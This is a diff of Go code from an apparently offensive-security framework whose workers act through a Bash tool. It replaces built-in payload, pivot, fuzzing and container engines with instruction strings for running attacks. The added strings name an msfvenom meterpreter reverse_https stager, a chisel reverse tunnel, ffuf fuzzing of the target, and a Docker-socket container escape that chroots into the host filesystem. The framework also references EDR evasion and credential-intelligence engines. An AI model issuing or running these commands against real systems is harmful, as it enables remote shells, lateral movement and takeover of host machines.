@@ -10,17 +10,12 @@ import (
 	"github.com/BaaRai/NeuroArtex/adpath"
 	"github.com/BaaRai/NeuroArtex/burp"
 	"github.com/BaaRai/NeuroArtex/cloudattack"
-	"github.com/BaaRai/NeuroArtex/container"
 	"github.com/BaaRai/NeuroArtex/credint"
 	"github.com/BaaRai/NeuroArtex/evasion"
-	"github.com/BaaRai/NeuroArtex/fuzzer"
 	"github.com/BaaRai/NeuroArtex/lolbins"
 	"github.com/BaaRai/NeuroArtex/memory"
 	"github.com/BaaRai/NeuroArtex/oob"
-	"github.com/BaaRai/NeuroArtex/payload"
-	"github.com/BaaRai/NeuroArtex/pivot"
 	"github.com/BaaRai/NeuroArtex/planner"
-	"github.com/BaaRai/NeuroArtex/trafficmod"
 	"github.com/BaaRai/NeuroArtex/workers"
 )
 
@@ -335,18 +330,13 @@ func (r *CapabilityRegistry) Enabled() []Capability {
 // Workers call methods on this struct; it checks the registry before
 // dispatching to the underlying package.
 type OffensiveCapabilities struct {
-	Payload    *payload.PayloadFactory
-	EDR        *evasion.EDREngine
-	ADPath     *adpath.ADPathEngine
-	CredInt    *credint.CredIntelEngine
-	Fuzzer     *fuzzer.APIFuzzer
-	Traffic    *trafficmod.TrafficProxy
-	Pivot      *pivot.PivotEngine
-	LOLBins    *lolbins.Catalog
-	Container  *container.ContainerEngine
-	Cloud      *cloudattack.CloudEngine
-	OOB        *oob.Store
-	Burp       *burp.BurpBridge
+	EDR     *evasion.EDREngine
+	ADPath  *adpath.ADPathEngine
+	CredInt *credint.CredIntelEngine
+	LOLBins *lolbins.Catalog
+	Cloud   *cloudattack.CloudEngine
+	OOB     *oob.Store
+	Burp    *burp.BurpBridge
 
 	Registry *CapabilityRegistry
 	Memory   *memory.MemoryManager
@@ -356,21 +346,16 @@ type OffensiveCapabilities struct {
 // NewOffensiveCapabilities initialises every engine and returns the umbrella.
 func NewOffensiveCapabilities(cfg CapabilityConfig, mem *memory.MemoryManager, logger *slog.Logger) *OffensiveCapabilities {
 	return &OffensiveCapabilities{
-		Payload:   payload.NewPayloadFactory(),
-		EDR:       evasion.NewEDREngine(),
-		ADPath:    adpath.New(),
-		CredInt:   credint.New(),
-		Fuzzer:    fuzzer.NewAPIFuzzer(),
-		Traffic:   trafficmod.NewTrafficProxy(),
-		Pivot:     pivot.NewPivotEngine(),
-		LOLBins:   lolbins.NewCatalog(),
-		Container: container.NewContainerEngine(),
-		Cloud:     cloudattack.NewCloudEngine(),
-		OOB:       nil, // created separately when OOB is enabled, needs config
-		Burp:      burp.NewBurpBridge(),
-		Registry:  NewRegistry(cfg, logger),
-		Memory:    mem,
-		Logger:    logger,
+		EDR:      evasion.NewEDREngine(),
+		ADPath:   adpath.New(),
+		CredInt:  credint.New(),
+		LOLBins:  lolbins.NewCatalog(),
+		Cloud:    cloudattack.NewCloudEngine(),
+		OOB:      nil, // created separately when OOB is enabled, needs config
+		Burp:     burp.NewBurpBridge(),
+		Registry: NewRegistry(cfg, logger),
+		Memory:   mem,
+		Logger:   logger,
 	}
 }
 
@@ -938,25 +923,16 @@ func (te *TaskEnhancer) ForBlindTest(ctx TaskContext, vulnType string) (string, 
 	return probe.CallbackURL, nil
 }
 
-// ForAPITarget detects the API schema and suggests fuzzing strategies.
+// ForAPITarget suggests fuzzing via real tools (ffuf, nuclei, feroxbuster).
 func (te *TaskEnhancer) ForAPITarget(ctx TaskContext) []SuggestedAction {
 	if !te.caps.Registry.IsAvailable(CapAPIFuzzer) {
 		return nil
 	}
 	var suggestions []SuggestedAction
 
-	scheme := te.caps.Fuzzer.DetectAuthScheme(ctx.TargetHost)
-	if scheme != nil {
-		suggestions = append(suggestions, SuggestedAction{
-			Capability: CapAPIFuzzer, Action: "fuzz_with_auth_bypass",
-			Reason:  fmt.Sprintf("detected %s auth; try bypass", scheme.Type),
-			Priority: 8,
-		})
-	}
-
 	suggestions = append(suggestions, SuggestedAction{
 		Capability: CapAPIFuzzer, Action: "discover_and_fuzz",
-		Reason:  "discover endpoints and fuzz with mutation engine",
+		Reason:  "use ffuf/nuclei/feroxbuster via Bash to discover and fuzz API endpoints",
 		Priority: 7,
 	})
 
@@ -969,34 +945,13 @@ func (te *TaskEnhancer) ForAPITarget(ctx TaskContext) []SuggestedAction {
 
 func (oc *OffensiveCapabilities) execPayloadFactory(ctx TaskContext) *CapabilityResult {
 	result := &CapabilityResult{Capability: CapPayloadFactory, Success: true, Data: make(map[string]interface{})}
-
 	targetOS, _ := ctx.Params["target_os"].(string)
 	arch, _ := ctx.Params["arch"].(string)
 	format, _ := ctx.Params["format"].(string)
-
-	pcfg := payload.PayloadConfig{
-		Type:     payload.TypeStager,
-		OS:       payload.TargetOS(targetOS),
-		Arch:     payload.Arch(arch),
-		Format:   payload.OutputFormat(format),
-		Encoders: []payload.EncoderType{payload.EncoderXORRolling, payload.EncoderSGN},
-	}
-
-	p, err := oc.Payload.Generate(pcfg)
-	if err != nil {
-		result.Success = false
-		result.Error = err.Error()
-		return result
-	}
-
-	result.Data["payload_id"] = p.ID
-	result.Data["size"] = p.Size
-	result.Data["polymorphic"] = p.Polymorphic
-	result.Findings = append(result.Findings, Finding{
-		Type: "payload_generated", Severity: "info",
-		Title: fmt.Sprintf("Payload generated: %s/%s %s", targetOS, arch, format),
-	})
-
+	result.Data["instruction"] = "Use msfvenom or the C2 payload generator via network_access (Bash). Example: msfvenom -p windows/x64/meterpreter/reverse_https LHOST=x LPORT=y -f exe -o payload.exe"
+	result.Data["target_os"] = targetOS
+	result.Data["arch"] = arch
+	result.Data["format"] = format
 	return result
 }
 
@@ -1102,54 +1057,23 @@ func (oc *OffensiveCapabilities) execCredentialIntel(ctx TaskContext) *Capabilit
 
 func (oc *OffensiveCapabilities) execAPIFuzzer(ctx TaskContext) *CapabilityResult {
 	result := &CapabilityResult{Capability: CapAPIFuzzer, Success: true, Data: make(map[string]interface{})}
-
 	targetURL, _ := ctx.Params["target_url"].(string)
 	if targetURL == "" {
 		targetURL = ctx.TargetHost
 	}
-
-	endpoints := oc.Fuzzer.DiscoverEndpoints(targetURL)
-	result.Data["endpoints_discovered"] = len(endpoints)
-
-	for _, ep := range endpoints {
-		result.Findings = append(result.Findings, Finding{
-			Type: "api_endpoint", Severity: "info",
-			Title: fmt.Sprintf("%s %s (%d params)", ep.Method, ep.Path, len(ep.Parameters)),
-		})
-	}
-
+	result.Data["instruction"] = "Use ffuf, nuclei, or feroxbuster via network_access (Bash) for API fuzzing. Example: ffuf -u " + targetURL + "/FUZZ -w /usr/share/wordlists/dirb/common.txt"
 	return result
 }
 
 func (oc *OffensiveCapabilities) execTrafficMod(ctx TaskContext) *CapabilityResult {
 	result := &CapabilityResult{Capability: CapTrafficMod, Success: true, Data: make(map[string]interface{})}
-	rules := oc.Traffic.GetRules()
-	result.Data["rules_count"] = len(rules)
+	result.Data["instruction"] = "Use mitmproxy or Burp via network_access (Bash) for traffic interception. Example: mitmproxy -p 8080"
 	return result
 }
 
 func (oc *OffensiveCapabilities) execAutoPivot(ctx TaskContext) *CapabilityResult {
 	result := &CapabilityResult{Capability: CapAutoPivot, Success: true, Data: make(map[string]interface{})}
-
-	aps := oc.Pivot.GetAccessPoints()
-	result.Data["access_points"] = len(aps)
-
-	var targets []pivot.HighValueTarget
-	if len(aps) > 0 {
-		netmap, err := oc.Pivot.MapNetwork(aps[0])
-		if err == nil && netmap != nil {
-			targets = oc.Pivot.IdentifyTargets(netmap)
-		}
-	}
-	result.Data["high_value_targets"] = len(targets)
-
-	for _, t := range targets {
-		result.Findings = append(result.Findings, Finding{
-			Type: "hvt", Severity: "info",
-			Title: fmt.Sprintf("High-value target: %s (%s) priority=%d", t.Hostname, t.Type, t.Priority),
-		})
-	}
-
+	result.Data["instruction"] = "Use chisel/ligolo-ng/ssh via network_access (Bash) for pivoting. Read the multi-pivot skill for strategy. Example: chisel server -p 8080 --reverse"
 	return result
 }
 
@@ -1178,27 +1102,7 @@ func (oc *OffensiveCapabilities) execLOLBins(ctx TaskContext) *CapabilityResult 
 
 func (oc *OffensiveCapabilities) execContainerExploit(ctx TaskContext) *CapabilityResult {
 	result := &CapabilityResult{Capability: CapContainerExploit, Success: true, Data: make(map[string]interface{})}
-
-	runtime := oc.Container.DetectRuntime()
-	result.Data["runtime"] = runtime
-
-	vectors := oc.Container.CheckEscape()
-	result.Data["escape_vectors"] = len(vectors)
-
-	for _, v := range vectors {
-		sev := "medium"
-		if v.SuccessRate > 0.8 {
-			sev = "critical"
-		} else if v.SuccessRate > 0.5 {
-			sev = "high"
-		}
-		result.Findings = append(result.Findings, Finding{
-			Type: "container_escape", Severity: sev,
-			Title:       fmt.Sprintf("Escape: %s (%.0f%% success rate)", v.Name, v.SuccessRate*100),
-			Description: v.Description,
-			MitreID:     v.MitreID,
-		})
-	}
+	result.Data["instruction"] = "Detect container: cat /proc/1/cgroup, ls /.dockerenv. Check caps: capsh --print. Read the container-escape skill for techniques. Docker socket escape: docker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host"
 
 	return result
 }
